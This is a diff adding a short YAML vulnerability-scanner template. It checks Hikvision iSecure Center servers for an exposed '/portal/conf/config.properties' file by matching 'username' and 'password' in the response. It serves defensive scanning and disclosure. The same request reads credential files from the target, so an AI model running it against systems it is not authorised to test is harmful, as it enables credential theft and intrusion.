@@ -1,0 +1,25 @@
+id: hikvision-isecure-info-leak
+info:
+  name: HIKVISION iSecure Center - Information Leak
+  severity: high
+  tags:
+  - infoleak
+  - iot
+  - hikvision
+  - vuln
+requests:
+- method: GET
+  path:
+  - '{{BaseURL}}/portal/conf/config.properties'
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '@bic'
+    - username
+    - password
+  - type: status
+    status:
+    - 200
